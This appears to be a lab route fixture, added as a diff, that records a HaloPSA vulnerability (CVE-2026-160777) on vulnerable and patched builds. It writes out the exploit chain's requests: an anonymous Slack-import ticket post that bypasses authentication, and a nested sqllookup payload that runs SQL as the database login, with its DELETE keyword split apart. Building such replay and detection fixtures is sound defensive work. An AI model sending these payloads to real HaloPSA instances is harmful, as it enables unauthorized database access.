@@ -1,0 +1,592 @@
+{
+ "arm": "patched",
+ "cve": "CVE-2026-160777",
+ "product": "halopsa",
+ "entry_sha256": "6fe4484b982b4af4d22acf81512a9fc9ee237138c76d53ef8ff00afd53b1f0e2",
+ "app_sha256": "e6b8806652a60048b3a73dc9d8229abcf6699e5d3c6a36fe418a845ad917405b",
+ "flags": {
+  "version": "2.250.115",
+  "app_name": "HaloPSA",
+  "database_version": "2250",
+  "fixed_by": "2.250.115",
+  "note": "the fix release: /api/Tickets requires a valid API key for every request shape, including the Slack-import body the vulnerable build waved through"
+ },
+ "reference": {
+  "target": "POST /api/Tickets?includeallwarnings=true",
+  "body_sha256": "321342615cca508ea4b52c4c2cda7032964a10eac182cbbfdfc6d1984592fb8a",
+  "source": "github.com/MSPNightmare/CVEs 0-Days/Halo/Halo2Shell/reproduce.py (fetched to tmp/ref-halo2shell)"
+ },
+ "routes": [
+  {
+   "method": "GET",
+   "target": "/",
+   "variants": [],
+   "note": "the HaloPSA sign-in page (the SPA shell); the API routes below are what the chain uses",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head><meta charset=\"utf-8\"><title>HaloPSA</title></head>\n<body class=\"page-mainscreen\"><div id=\"react-root\"><h1>HaloPSA</h1><p>Sign in to HaloPSA</p></div></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head><meta charset=\"utf-8\"><title>HaloPSA</title></head>\n<body class=\"page-mainscreen\"><div id=\"react-root\"><h1>HaloPSA</h1><p>Sign in to HaloPSA</p></div></body></html>\n",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head><meta charset=\"utf-8\"><title>HaloPSA</title></head>\n<body class=\"page-mainscreen\"><div id=\"react-root\"><h1>HaloPSA</h1><p>Sign in to HaloPSA</p></div></body></html>\n",
+   "response_sha256": "e11acdc55153991476bb8284f831c6fa2af62699f649488bf95520ceae606ab2"
+  },
+  {
+   "method": "GET",
+   "target": "/favicon.ico",
+   "variants": [],
+   "note": "not shipped by this deployment: IIS's own 404 page, both arms",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<html><head><title>IIS 10.0 Detailed Error - 404.0 - Not Found</title></head>\n<body><h1>HTTP Error 404.0 - Not Found</h1>\n<p>The resource you are looking for has been removed, had its name changed, or is temporarily unavailable.</p></body></html>",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<html><head><title>IIS 10.0 Detailed Error - 404.0 - Not Found</title></head>\n<body><h1>HTTP Error 404.0 - Not Found</h1>\n<p>The resource you are looking for has been removed, had its name changed, or is temporarily unavailable.</p></body></html>",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<html><head><title>IIS 10.0 Detailed Error - 404.0 - Not Found</title></head>\n<body><h1>HTTP Error 404.0 - Not Found</h1>\n<p>The resource you are looking for has been removed, had its name changed, or is temporarily unavailable.</p></body></html>",
+   "response_sha256": "d135d129ec13a1b91b6474d4bb30acd7b7c7fec881582f949f36df395a32cffd"
+  },
+  {
+   "method": "GET",
+   "target": "/robots.txt",
+   "variants": [],
+   "note": "not shipped by this deployment: IIS's own 404 page, both arms",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 404,
+     "body": "<html><head><title>IIS 10.0 Detailed Error - 404.0 - Not Found</title></head>\n<body><h1>HTTP Error 404.0 - Not Found</h1>\n<p>The resource you are looking for has been removed, had its name changed, or is temporarily unavailable.</p></body></html>",
+     "content_type": "text/html; charset=utf-8"
+    },
+    "patched": {
+     "status": 404,
+     "body": "<html><head><title>IIS 10.0 Detailed Error - 404.0 - Not Found</title></head>\n<body><h1>HTTP Error 404.0 - Not Found</h1>\n<p>The resource you are looking for has been removed, had its name changed, or is temporarily unavailable.</p></body></html>",
+     "content_type": "text/html; charset=utf-8"
+    }
+   },
+   "status": 404,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "text/html; charset=utf-8"
+   },
+   "response_body": "<html><head><title>IIS 10.0 Detailed Error - 404.0 - Not Found</title></head>\n<body><h1>HTTP Error 404.0 - Not Found</h1>\n<p>The resource you are looking for has been removed, had its name changed, or is temporarily unavailable.</p></body></html>",
+   "response_sha256": "d135d129ec13a1b91b6474d4bb30acd7b7c7fec881582f949f36df395a32cffd"
+  },
+  {
+   "method": "GET",
+   "target": "/api/InstanceInfo?include_mobile_info=true",
+   "variants": [],
+   "note": "the anonymous build fingerprint the PoC's verify_build reads: app_name HaloPSA, app_version (the arm's own version) and database_version 2250 on both arms",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"app_name\":\"HaloPSA\",\"app_version\":\"2.250.112\",\"database_version\":\"2250\",\"is_cloud\":true,\"mobile_latest_version\":\"4.4.3\",\"mobile_outdated\":false,\"server_time\":\"2026-12-31T09:00:00Z\",\"timezone\":\"UTC\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"app_name\":\"HaloPSA\",\"app_version\":\"2.250.115\",\"database_version\":\"2250\",\"is_cloud\":true,\"mobile_latest_version\":\"4.4.3\",\"mobile_outdated\":false,\"server_time\":\"2026-12-31T09:00:00Z\",\"timezone\":\"UTC\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"app_name\":\"HaloPSA\",\"app_version\":\"2.250.115\",\"database_version\":\"2250\",\"is_cloud\":true,\"mobile_latest_version\":\"4.4.3\",\"mobile_outdated\":false,\"server_time\":\"2026-12-31T09:00:00Z\",\"timezone\":\"UTC\"}",
+   "response_sha256": "e11d59122edb745e4fb00364f0c8f9dea36e55ddb55c4ea575816ff9d3a14487"
+  },
+  {
+   "method": "GET",
+   "target": "/api/Tickets/43901",
+   "variants": [],
+   "note": "the authenticated agent read the entry's URI prefix also claims: /api/tickets carries no method, so this honest GET is answered inline too - the trade lab/papercut-160619 declares for its device_rpc_path prefix. It is a *negative* fixture for the uri_regex variant (the regex is anchored) and a live positive of the gateway prefix",
+   "body": "",
+   "content_type": "",
+   "request_headers": {
+    "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+   },
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43901,\"impact\":1,\"notify_mobile_user\":false,\"operator_userid\":18,\"revision\":3,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43901,\"impact\":1,\"notify_mobile_user\":false,\"operator_userid\":18,\"revision\":3,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43901,\"impact\":1,\"notify_mobile_user\":false,\"operator_userid\":18,\"revision\":3,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+   "response_sha256": "96c2bd5f41157f897f415d2585caee1615446cdd4554799506ce4aef79dacde7"
+  },
+  {
+   "method": "GET",
+   "target": "/api/SetupTabGroup",
+   "variants": [],
+   "note": "an authenticated-only endpoint left unauthenticated: 401 on both arms; the PoC uses it to confirm its temporary application was revoked (a still-live key answers 200)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  },
+  {
+   "method": "GET",
+   "target": "/api/Tickets/43901",
+   "variants": [],
+   "note": "the same read without a key: 401 on both arms - the GET surface never had the bypass; the declaration exists so a probe without headers gets the origin's real answer instead of a synthesized 404 (vnu's routes.json/probes contract only replays declared requests)",
+   "body": "",
+   "content_type": "",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  },
+  {
+   "method": "POST",
+   "target": "/api/EmailTemplate",
+   "variants": [],
+   "note": "the same template post without a key: 401 on both arms (only the Slack-import POST had the bypass)",
+   "body": "[{\"body_html\":\"$WORKFLOWPROGRESS\",\"html\":true,\"id\":4381,\"name\":\"HALOPSA-OP-TEMPLATE-deadbeef\",\"subject\":\"HALOPSA-OP\"}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  },
+  {
+   "method": "POST",
+   "target": "/api/EmailTemplate",
+   "variants": [],
+   "note": "the chain stages the disposal template with the stolen key: authenticated POST, 201 on both arms - the fix did not touch template CRUD",
+   "body": "[{\"body_html\":\"$WORKFLOWPROGRESS\",\"html\":true,\"id\":4381,\"name\":\"HALOPSA-OP-TEMPLATE-deadbeef\",\"subject\":\"HALOPSA-OP\"}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {
+    "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+   },
+   "responses": {
+    "vuln": {
+     "status": 201,
+     "body": "{\"id\":4381,\"revision\":1}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 201,
+     "body": "{\"id\":4381,\"revision\":1}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 201,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"id\":4381,\"revision\":1}",
+   "response_sha256": "0b59170d2b88df8dbc617960b7def3e30ca6fcab976c0572d1a41cee8202d163"
+  },
+  {
+   "method": "POST",
+   "target": "/api/FieldInfo?bulkresponse=true",
+   "variants": [],
+   "note": "the same field read without a key: 401 on both arms",
+   "body": "[{\"_testsql\":true,\"extratype\":2,\"id\":256,\"load_type\":0,\"name\":\"HALOPSA_OP_SQL\",\"sql_connection_type\":1,\"sqllookup\":\"SET NOCOUNT ON;\\nDECLARE @d nvarchar(max)=N'MERGE Device AS t USING (SELECT did FROM Device WHERE dinvno=N'''+N'HALOPSA-OP-deadbeef'+N''') AS s ON t.did=s.did WHEN MATCHED THEN DEL'+N'ETE;';\\nEXEC(@d);\\nIF EXISTS (SELECT 1 FROM Device WHERE dinvno=N'HALOPSA-OP-deadbeef') THROW 51000, N'HALOPSA cleanup incomplete', 1;\\nSELECT 1 AS id, N'dbo' AS display;\",\"type\":2}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  },
+  {
+   "method": "POST",
+   "target": "/api/FieldInfo?bulkresponse=true",
+   "variants": [],
+   "note": "the PoC's authenticated SQL primitive (_testsql): the vuln arm answers the field's sqllookup result ('dbo' - the app's own database login); the field never existed on the patched arm, which answers the empty field set. Not claimed by the entry: it is honest authenticated API traffic and the vendor's sqllookup WAF rule is deliberately not mirrored (lab/exploits/CVE-2026-160777/manifest.json names that as the omission)",
+   "body": "[{\"_testsql\":true,\"extratype\":2,\"id\":256,\"load_type\":0,\"name\":\"HALOPSA_OP_SQL\",\"sql_connection_type\":1,\"sqllookup\":\"SET NOCOUNT ON;\\nDECLARE @d nvarchar(max)=N'MERGE Device AS t USING (SELECT did FROM Device WHERE dinvno=N'''+N'HALOPSA-OP-deadbeef'+N''') AS s ON t.did=s.did WHEN MATCHED THEN DEL'+N'ETE;';\\nEXEC(@d);\\nIF EXISTS (SELECT 1 FROM Device WHERE dinvno=N'HALOPSA-OP-deadbeef') THROW 51000, N'HALOPSA cleanup incomplete', 1;\\nSELECT 1 AS id, N'dbo' AS display;\",\"type\":2}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {
+    "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+   },
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"values\":[{\"display\":\"dbo\",\"id\":\"1\"}]}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"messages\":[\"No fields found for this object\"],\"values\":[]}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"messages\":[\"No fields found for this object\"],\"values\":[]}",
+   "response_sha256": "5870598ef92049aac20370333a86a9564cdb317dbdc45da14f49eb0eea96057f"
+  },
+  {
+   "method": "POST",
+   "target": "/api/Tickets",
+   "variants": [
+    "tickets_collection_post"
+   ],
+   "note": "the same endpoint called correctly (agent post with a valid API key, no import fields): 201 on both arms - the reason this row must be declared is that a route row whose target matches the entry's uri_regex has to be claimed by that variant (gen_store_entry.py's check_variants rule), and the gateway answers it inline as well",
+   "body": "[{\"contact\":\"k.rios\",\"details\":\"3rd floor\",\"impact\":3,\"notify_mobile_user\":true,\"site_id\":1,\"summary\":\"Printer offline\",\"urgency\":3}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {
+    "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+   },
+   "responses": {
+    "vuln": {
+     "status": 201,
+     "body": "{\"details\":\"3rd floor\",\"id\":43902,\"impact\":3,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"Printer offline\",\"urgency\":3}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 201,
+     "body": "{\"details\":\"3rd floor\",\"id\":43902,\"impact\":3,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"Printer offline\",\"urgency\":3}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 201,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"details\":\"3rd floor\",\"id\":43902,\"impact\":3,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"Printer offline\",\"urgency\":3}",
+   "response_sha256": "77153971a11c24259a9770f37f5820820cc49ebeb3f4567f98a7d2396ec625d3"
+  },
+  {
+   "method": "POST",
+   "target": "/api/Tickets",
+   "variants": [
+    "tickets_collection_post",
+    "slack_import_body"
+   ],
+   "note": "the authenticated twin of the PoC's lookahead call: same body, WITH the key the SQL step minted - 201 on both arms too (the patched build serves correctly-authenticated import posts; it only stopped serving them anonymously)",
+   "body": "[{\"_importtype\":\"slack\",\"_isimport\":true,\"_validate_only\":true,\"details\":\"controlled operator-chain fixture\",\"impact\":1,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {
+    "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+   },
+   "responses": {
+    "vuln": {
+     "status": 201,
+     "body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43901,\"impact\":1,\"notify_mobile_user\":false,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 201,
+     "body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43901,\"impact\":1,\"notify_mobile_user\":false,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 201,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43901,\"impact\":1,\"notify_mobile_user\":false,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+   "response_sha256": "5d1bbeb95191097f4c36c1b7542d949e8c0ad22514d40aab5f8865e3177415a3"
+  },
+  {
+   "method": "POST",
+   "target": "/api/Tickets",
+   "variants": [
+    "tickets_collection_post",
+    "slack_import_body"
+   ],
+   "note": "THE bypass (the CVE itself): the anonymous Slack-import validation post - in the vulnerable build the body's _isimport/_importtype=slack flags answer 201 with a created ticket; the fix makes the endpoint demand a valid key for every request shape and this exact request now gets 401 'Authorization has been denied for this request.'",
+   "body": "[{\"_importtype\":\"slack\",\"_isimport\":true,\"_validate_only\":true,\"details\":\"controlled operator-chain fixture\",\"impact\":1,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 201,
+     "body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43901,\"impact\":1,\"notify_mobile_user\":false,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  },
+  {
+   "method": "POST",
+   "target": "/api/Tickets?includeallwarnings=true",
+   "variants": [
+    "tickets_collection_post",
+    "slack_import_body"
+   ],
+   "note": "THE REFERENCE REQUEST (the PoC's asset_action_sql call): the action-bearing anonymous post whose extra_actions[].new_asset.fields[0].sqllookup the vulnerable build executes as the database login (the response itself carries no SQL output - the SQL's result surfaces through the FieldInfo row above and the preview below); patched: the same 401",
+   "body": "[{\"_dont_fire_automations\":true,\"_importtype\":\"slack\",\"_isimport\":true,\"_prevent_outgoing\":true,\"details\":\"controlled operator-chain SQL step\",\"extra_actions\":[{\"action_systemid\":128,\"new_asset\":{\"_donotvalidate\":true,\"_ignore_mandatory\":true,\"assettype_id\":1,\"do_not_apply_template_in_the_api\":true,\"fields\":[{\"access_level\":0,\"extratype\":2,\"id\":999999,\"load_type\":0,\"name\":\"HALOPSA_OP_SQL\",\"sql_connection_type\":1,\"sqllookup\":\"SET NOCOUNT ON;\\nDECLARE @d nvarchar(max)=N'MERGE Device AS t USING (SELECT did FROM Device WHERE dinvno=N'''+N'HALOPSA-OP-deadbeef'+N''') AS s ON t.did=s.did WHEN MATCHED THEN DEL'+N'ETE;';\\nEXEC(@d);\\nIF EXISTS (SELECT 1 FROM Device WHERE dinvno=N'HALOPSA-OP-deadbeef') THROW 51000, N'HALOPSA cleanup incomplete', 1;\\nSELECT 1 AS id, N'dbo' AS display;\",\"typeinfo_id\":999999,\"validate\":\"V\",\"value\":\"1\"}],\"inactive\":true,\"inventory_number\":\"HALOPSA-OP-deadbeef\",\"site_id\":1},\"note_html\":\"controlled\",\"outcome\":\"Controlled operator SQL\"},{\"new_ticket\":{\"_novalidate\":true,\"deleted\":true,\"details\":\"cleanup\",\"id\":43901,\"summary\":\"cleanup\"},\"note_html\":\"cleanup\",\"outcome\":\"Fixture cleanup\"}],\"impact\":1,\"sendack\":false,\"summary\":\"HALOPSA-OP-deadbeef\",\"urgency\":1}]",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 201,
+     "body": "{\"details\":\"controlled operator-chain fixture\",\"id\":43902,\"impact\":1,\"notify_mobile_user\":false,\"revision\":1,\"site_id\":1,\"status\":4,\"summary\":\"HALOPSA-OP-LOOKAHEAD-deadbeef\",\"urgency\":1}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  },
+  {
+   "method": "POST",
+   "target": "/api/EmailTemplate/preview",
+   "variants": [
+    "email_template_preview_post"
+   ],
+   "note": "the chain's second stage, called the way the PoC calls it (with X-Halo-Api-Key, the temporary admin key): 200 on both arms - the vuln arm's render still carries the staged template's SQL output, the patched arm renders the stored template unchanged",
+   "body": "{\"id\":4381,\"ticket_to_preview\":43901}",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {
+    "x-halo-api-key": "b7d9f4c2-31ae-4e58-9c6d-2f8a51e0c3b7"
+   },
+   "responses": {
+    "vuln": {
+     "status": 200,
+     "body": "{\"body_html\":\"<!-- CoreHtmlToImage v1.0.1 (wkhtmltoimage 0.12.5) -->\\n$WORKFLOWPROGRESS\\nHALOPSA_OP_SQL=dbo\\n\",\"body_text\":\"HALOPSA-OP\",\"id\":4381,\"subject\":\"HALOPSA-OP\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 200,
+     "body": "{\"body_html\":\"<!-- CoreHtmlToImage v1.0.1 (wkhtmltoimage 0.12.6) -->\\n$WORKFLOWPROGRESS\\n\",\"body_text\":\"HALOPSA-OP\",\"id\":4381,\"subject\":\"HALOPSA-OP\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 200,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"body_html\":\"<!-- CoreHtmlToImage v1.0.1 (wkhtmltoimage 0.12.6) -->\\n$WORKFLOWPROGRESS\\n\",\"body_text\":\"HALOPSA-OP\",\"id\":4381,\"subject\":\"HALOPSA-OP\"}",
+   "response_sha256": "58012656f6d68b5d8ad612ff6f94d8ce63bfe10310376fe6f10831fca56b8744"
+  },
+  {
+   "method": "POST",
+   "target": "/api/EmailTemplate/preview",
+   "variants": [
+    "email_template_preview_post"
+   ],
+   "note": "the same preview without a key: 401 on both arms (the PoC only ever reaches it with the key the SQL step minted; lab/apps/halo.md corrects this lane's first plan, which had the vuln arm answering this anonymously with 200)",
+   "body": "{\"id\":4381,\"ticket_to_preview\":43901}",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {},
+   "responses": {
+    "vuln": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  },
+  {
+   "method": "POST",
+   "target": "/api/EmailTemplate/preview",
+   "variants": [
+    "email_template_preview_post"
+   ],
+   "note": "preview with a *revoked* key (the PoC revokes its temporary application at the end of a run): 401 on both arms - the same 401 the anonymous call gets, proving 401 here means'no valid key', not 'endpoint missing'",
+   "body": "{\"id\":4381,\"ticket_to_preview\":43901}",
+   "content_type": "application/json; charset=utf-8",
+   "request_headers": {
+    "x-halo-api-key": "00000000-0000-4000-8000-000000000000"
+   },
+   "responses": {
+    "vuln": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    },
+    "patched": {
+     "status": 401,
+     "body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+     "content_type": "application/json; charset=utf-8"
+    }
+   },
+   "status": 401,
+   "headers": {
+    "server": "Microsoft-IIS/10.0",
+    "x-powered-by": "ASP.NET",
+    "cache-control": "private",
+    "content-type": "application/json; charset=utf-8"
+   },
+   "response_body": "{\"Message\":\"Authorization has been denied for this request.\"}",
+   "response_sha256": "5267b8f152b81ed1e4dcbf760722f41139fad9f737b0c92a734ea35e022aa7bf"
+  }
+ ]
+}
